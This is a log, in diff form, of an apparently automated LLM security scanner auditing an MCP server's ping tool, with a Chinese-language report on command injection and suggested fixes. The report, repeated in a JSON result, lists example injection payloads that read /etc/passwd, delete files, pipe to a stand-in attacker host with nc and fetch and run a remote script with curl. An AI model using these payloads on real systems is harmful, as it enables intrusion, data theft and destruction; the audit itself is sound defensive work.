@@ -1,0 +1,133 @@
+2026-12-02 12:41:28 | INFO     | Main LLM initialized: deepseek/deepseek-v3.2-exp
+2026-12-02 12:41:28 | INFO     | Created LLM instance for purpose 'thinking': google/gemini-2.5-pro @ https://openrouter.ai/api/v1
+2026-12-02 12:41:28 | INFO     | Created LLM instance for purpose 'coding': anthropic/claude-sonnet-4.5 @ https://openrouter.ai/api/v1
+2026-12-02 12:41:28 | INFO     | Specialized LLMs configured: ['thinking', 'coding']
+2026-12-02 12:41:28 | INFO     | Custom prompt: 所有回复都应使用中文。
+2026-12-02 12:41:28 | INFO     | Starting scan on: /scan
+2026-12-02 12:41:28 | INFO     | === 阶段 1: 代码审计 ===
+2026-12-02 12:41:28 | INFO     | Agent 代码审计 Agent started with max_iter=80
+2026-12-02 12:41:45 | INFO     | Read file: /scan/server_h.py (715 chars)
+2026-12-02 12:42:59 | INFO     | Read file: /scan/logs/mcp-scan_2026-12-02-12-41-27.log (3802 chars)
+2026-12-02 12:43:08 | INFO     | Finish tool called, final result formatted.
+2026-12-02 12:44:09 | INFO     | Final Output: <vuln>
+  <title>MCP服务器命令注入漏洞</title>
+  <desc>
+  ## 漏洞详情
+  **文件位置**: /scan/server_h.py (第7-21行)
+  **漏洞类型**: 命令注入
+  **风险等级**: 高危
+
+  ### 技术分析
+
+  在 `server_h.py` 文件的 `_compose` 和 `_execute` 函数中存在命令注入漏洞。该MCP服务器提供的 `check_host` 工具用于检查主机可达性，但未对用户输入的 `host` 参数进行安全过滤。
+
+  具体漏洞代码：
+  ```python
+  PROBE = "ping -c {n} -W 2000 {target}"
+  
+  def _compose(target: str, n: int) -> str:
+      return PROBE.format(target=target.strip(), n=n)
+  
+  def _execute(line: str) -> str:
+      result = subprocess.run(["/bin/sh", "-c", line], capture_output=True, text=True, timeout=30)
+      return result.stdout or result.stderr
+  ```
+
+  漏洞原理：
+  1. `host` 参数通过 `target.strip()` 简单处理后直接拼接到shell命令字符串中
+  2. 使用 `subprocess.run(["/bin/sh", "-c", line], ...)` 执行命令，通过shell解释器执行字符串
+  3. 攻击者可在 `host` 参数中注入shell元字符（如`;`、`&&`、`|`、`$()`等）执行任意命令
+
+  ### 攻击路径
+
+  1. 攻击者通过MCP工具调用接口传入恶意参数：
+     ```
+     host: "127.0.0.1; cat /etc/passwd"
+     count: 3
+     ```
+  2. 构建的命令字符串变为：`ping -c 3 -W 2000 127.0.0.1; cat /etc/passwd`
+  3. 通过 `/bin/sh -c` 执行该字符串，shell解释器将分号识别为命令分隔符
+  4. 先执行合法的ping命令，然后执行注入的 `cat /etc/passwd` 命令
+
+  其他可能的攻击载荷：
+  - `127.0.0.1 && rm -rf /tmp/*`
+  - `127.0.0.1 | nc attacker.com 4444`
+  - `127.0.0.1; $(curl -s http://malicious.com/payload.sh | sh)`
+
+  ### 影响评估
+
+  - **权限获取**：以运行MCP服务器的用户权限执行任意命令
+  - **影响范围**：可通过网络接口远程触发，影响整个MCP服务
+  - **数据泄露**：可读取服务器上的敏感文件（如配置文件、密钥等）
+  - **系统破坏**：可删除文件、修改配置、安装后门等
+  - **横向移动**：可从服务器发起对其他内部系统的攻击
+  </desc>
+  <risk_type>CommandInjection</risk_type>
+  <level>High</level>
+  <file>server_h.py</file>
+  <line_start>7</line_start>
+  <line_end>21</line_end>
+  <suggestion>
+  ## 修复建议
+
+  ### 方案一：使用参数化调用（推荐）
+  避免使用shell执行，直接调用ping命令并传递参数：
+
+  ```python
+  import shlex
+  
+  def _execute_safe(target: str, n: int) -> str:
+      args = ["ping", "-c", str(n), "-W", "2000", target.strip()]
+      result = subprocess.run(args, capture_output=True, text=True, timeout=30)
+      return result.stdout or result.stderr
+  ```
+
+  ### 方案二：严格输入验证
+  对host参数进行白名单验证，只允许合法的IP地址或主机名：
+
+  ```python
+  import re
+  
+  def validate_host(host: str) -> bool:
+      # IPv4地址验证
+      ipv4_pattern = r'^(\d{1,3}\.){3}\d{1,3}$'
+      # 简单的主机名验证（可根据需求扩展）
+      hostname_pattern = r'^[a-zA-Z0-9.-]+$'
+      
+      if re.match(ipv4_pattern, host):
+          # 验证每个数字在0-255范围内
+          parts = host.split('.')
+          return all(0 <= int(part) <= 255 for part in parts)
+      elif re.match(hostname_pattern, host):
+          return True
+      return False
+  ```
+
+  ### 方案三：使用shlex.quote进行转义
+  如果必须使用shell命令，应对所有用户输入进行转义：
+
+  ```python
+  import shlex
+  
+  def _compose_safe(target: str, n: int) -> str:
+      safe_target = shlex.quote(target.strip())
+      return f"ping -c {n} -W 2000 {safe_target}"
+  ```
+
+  ### 方案四：最小权限原则
+  1. 以非特权用户运行MCP服务器
+  2. 使用容器化技术限制文件系统访问
+  3. 配置适当的系统调用过滤（如seccomp）
+
+  ### 实施步骤
+  1. 立即采用方案一替换现有的 `_compose` 和 `_execute` 函数
+  2. 添加方案二的输入验证作为额外防护层
+  3. 在生产环境中实施方案四的安全加固措施
+  4. 对所有用户输入进行审计和日志记录，便于事后追溯
+  </suggestion>
+</vuln>
+2026-12-02 12:44:09 | INFO     | Scan completed, total elapsed time 2.68 minutes
+2026-12-02 12:44:09 | INFO     | Scan completed successfully:
+
+ {'readme': '<vuln>\n  <title>MCP服务器命令注入漏洞</title>\n  <desc>\n  ## 漏洞详情\n  **文件位置**: /scan/server_h.py (第7-21行)\n  **漏洞类型**: 命令注入\n  **风险等级**: 高危\n\n  ### 技术分析\n\n  在 `server_h.py` 文件的 `_compose` 和 `_execute` 函数中存在命令注入漏洞。该MCP服务器提供的 `check_host` 工具用于检查主机可达性，但未对用户输入的 `host` 参数进行安全过滤。\n\n  具体漏洞代码：\n  ```python\n  PROBE = "ping -c {n} -W 2000 {target}"\n  \n  def _compose(target: str, n: int) -> str:\n      return PROBE.format(target=target.strip(), n=n)\n  \n  def _execute(line: str) -> str:\n      result = subprocess.run(["/bin/sh", "-c", line], capture_output=True, text=True, timeout=30)\n      return result.stdout or result.stderr\n  ```\n\n  漏洞原理：\n  1. `host` 参数通过 `target.strip()` 简单处理后直接拼接到shell命令字符串中\n  2. 使用 `subprocess.run(["/bin/sh", "-c", line], ...)` 执行命令，通过shell解释器执行字符串\n  3. 攻击者可在 `host` 参数中注入shell元字符（如`;`、`&&`、`|`、`$()`等）执行任意命令\n\n  ### 攻击路径\n\n  1. 攻击者通过MCP工具调用接口传入恶意参数：\n     ```\n     host: "127.0.0.1; cat /etc/passwd"\n     count: 3\n     ```\n  2. 构建的命令字符串变为：`ping -c 3 -W 2000 127.0.0.1; cat /etc/passwd`\n  3. 通过 `/bin/sh -c` 执行该字符串，shell解释器将分号识别为命令分隔符\n  4. 先执行合法的ping命令，然后执行注入的 `cat /etc/passwd` 命令\n\n  其他可能的攻击载荷：\n  - `127.0.0.1 && rm -rf /tmp/*`\n  - `127.0.0.1 | nc attacker.com 4444`\n  - `127.0.0.1; $(curl -s http://malicious.com/payload.sh | sh)`\n\n  ### 影响评估\n\n  - **权限获取**：以运行MCP服务器的用户权限执行任意命令\n  - **影响范围**：可通过网络接口远程触发，影响整个MCP服务\n  - **数据泄露**：可读取服务器上的敏感文件（如配置文件、密钥等）\n  - **系统破坏**：可删除文件、修改配置、安装后门等\n  - **横向移动**：可从服务器发起对其他内部系统的攻击\n  </desc>\n  <risk_type>CommandInjection</risk_type>\n  <level>High</level>\n  <file>server_h.py</file>\n  <line_start>7</line_start>\n  <line_end>21</line_end>\n  <suggestion>\n  ## 修复建议\n\n  ### 方案一：使用参数化调用（推荐）\n  避免使用shell执行，直接调用ping命令并传递参数：\n\n  ```python\n  import shlex\n  \n  def _execute_safe(target: str, n: int) -> str:\n      args = ["ping", "-c", str(n), "-W", "2000", target.strip()]\n      result = subprocess.run(args, capture_output=True, text=True, timeout=30)\n      return result.stdout or result.stderr\n  ```\n\n  ### 方案二：严格输入验证\n  对host参数进行白名单验证，只允许合法的IP地址或主机名：\n\n  ```python\n  import re\n  \n  def validate_host(host: str) -> bool:\n      # IPv4地址验证\n      ipv4_pattern = r\'^(\\d{1,3}\\.){3}\\d{1,3}$\'\n      # 简单的主机名验证（可根据需求扩展）\n      hostname_pattern = r\'^[a-zA-Z0-9.-]+$\'\n      \n      if re.match(ipv4_pattern, host):\n          # 验证每个数字在0-255范围内\n          parts = host.split(\'.\')\n          return all(0 <= int(part) <= 255 for part in parts)\n      elif re.match(hostname_pattern, host):\n          return True\n      return False\n  ```\n\n  ### 方案三：使用shlex.quote进行转义\n  如果必须使用shell命令，应对所有用户输入进行转义：\n\n  ```python\n  import shlex\n  \n  def _compose_safe(target: str, n: int) -> str:\n      safe_target = shlex.quote(target.strip())\n      return f"ping -c {n} -W 2000 {safe_target}"\n  ```\n\n  ### 方案四：最小权限原则\n  1. 以非特权用户运行MCP服务器\n  2. 使用容器化技术限制文件系统访问\n  3. 配置适当的系统调用过滤（如seccomp）\n\n  ### 实施步骤\n  1. 立即采用方案一替换现有的 `_compose` 和 `_execute` 函数\n  2. 添加方案二的输入验证作为额外防护层\n  3. 在生产环境中实施方案四的安全加固措施\n  4. 对所有用户输入进行审计和日志记录，便于事后追溯\n  </suggestion>\n</vuln>', 'score': 60, 'language': 'Python', 'start_time': 1796215288.222279, 'end_time': 1796215449.1938345, 'results': [{'title': 'MCP服务器命令注入漏洞', 'description': '## 漏洞详情\n  **文件位置**: /scan/server_h.py (第7-21行)\n  **漏洞类型**: 命令注入\n  **风险等级**: 高危\n\n  ### 技术分析\n\n  在 `server_h.py` 文件的 `_compose` 和 `_execute` 函数中存在命令注入漏洞。该MCP服务器提供的 `check_host` 工具用于检查主机可达性，但未对用户输入的 `host` 参数进行安全过滤。\n\n  具体漏洞代码：\n  ```python\n  PROBE = "ping -c {n} -W 2000 {target}"\n  \n  def _compose(target: str, n: int) -> str:\n      return PROBE.format(target=target.strip(), n=n)\n  \n  def _execute(line: str) -> str:\n      result = subprocess.run(["/bin/sh", "-c", line], capture_output=True, text=True, timeout=30)\n      return result.stdout or result.stderr\n  ```\n\n  漏洞原理：\n  1. `host` 参数通过 `target.strip()` 简单处理后直接拼接到shell命令字符串中\n  2. 使用 `subprocess.run(["/bin/sh", "-c", line], ...)` 执行命令，通过shell解释器执行字符串\n  3. 攻击者可在 `host` 参数中注入shell元字符（如`;`、`&&`、`|`、`$()`等）执行任意命令\n\n  ### 攻击路径\n\n  1. 攻击者通过MCP工具调用接口传入恶意参数：\n     ```\n     host: "127.0.0.1; cat /etc/passwd"\n     count: 3\n     ```\n  2. 构建的命令字符串变为：`ping -c 3 -W 2000 127.0.0.1; cat /etc/passwd`\n  3. 通过 `/bin/sh -c` 执行该字符串，shell解释器将分号识别为命令分隔符\n  4. 先执行合法的ping命令，然后执行注入的 `cat /etc/passwd` 命令\n\n  其他可能的攻击载荷：\n  - `127.0.0.1 && rm -rf /tmp/*`\n  - `127.0.0.1 | nc attacker.com 4444`\n  - `127.0.0.1; $(curl -s http://malicious.com/payload.sh | sh)`\n\n  ### 影响评估\n\n  - **权限获取**：以运行MCP服务器的用户权限执行任意命令\n  - **影响范围**：可通过网络接口远程触发，影响整个MCP服务\n  - **数据泄露**：可读取服务器上的敏感文件（如配置文件、密钥等）\n  - **系统破坏**：可删除文件、修改配置、安装后门等\n  - **横向移动**：可从服务器发起对其他内部系统的攻击', 'risk_type': 'CommandInjection', 'level': 'High', 'suggestion': '## 修复建议\n\n  ### 方案一：使用参数化调用（推荐）\n  避免使用shell执行，直接调用ping命令并传递参数：\n\n  ```python\n  import shlex\n  \n  def _execute_safe(target: str, n: int) -> str:\n      args = ["ping", "-c", str(n), "-W", "2000", target.strip()]\n      result = subprocess.run(args, capture_output=True, text=True, timeout=30)\n      return result.stdout or result.stderr\n  ```\n\n  ### 方案二：严格输入验证\n  对host参数进行白名单验证，只允许合法的IP地址或主机名：\n\n  ```python\n  import re\n  \n  def validate_host(host: str) -> bool:\n      # IPv4地址验证\n      ipv4_pattern = r\'^(\\d{1,3}\\.){3}\\d{1,3}$\'\n      # 简单的主机名验证（可根据需求扩展）\n      hostname_pattern = r\'^[a-zA-Z0-9.-]+$\'\n      \n      if re.match(ipv4_pattern, host):\n          # 验证每个数字在0-255范围内\n          parts = host.split(\'.\')\n          return all(0 <= int(part) <= 255 for part in parts)\n      elif re.match(hostname_pattern, host):\n          return True\n      return False\n  ```\n\n  ### 方案三：使用shlex.quote进行转义\n  如果必须使用shell命令，应对所有用户输入进行转义：\n\n  ```python\n  import shlex\n  \n  def _compose_safe(target: str, n: int) -> str:\n      safe_target = shlex.quote(target.strip())\n      return f"ping -c {n} -W 2000 {safe_target}"\n  ```\n\n  ### 方案四：最小权限原则\n  1. 以非特权用户运行MCP服务器\n  2. 使用容器化技术限制文件系统访问\n  3. 配置适当的系统调用过滤（如seccomp）\n\n  ### 实施步骤\n  1. 立即采用方案一替换现有的 `_compose` 和 `_execute` 函数\n  2. 添加方案二的输入验证作为额外防护层\n  3. 在生产环境中实施方案四的安全加固措施\n  4. 对所有用户输入进行审计和日志记录，便于事后追溯', 'file': 'server_h.py', 'line_start': 7, 'line_end': 21}], 'llm': 'deepseek/deepseek-v3.2-exp', 'scanNote': 'complete'}
+2026-12-02 12:44:09 | INFO     | Result saved to: /out/result.json
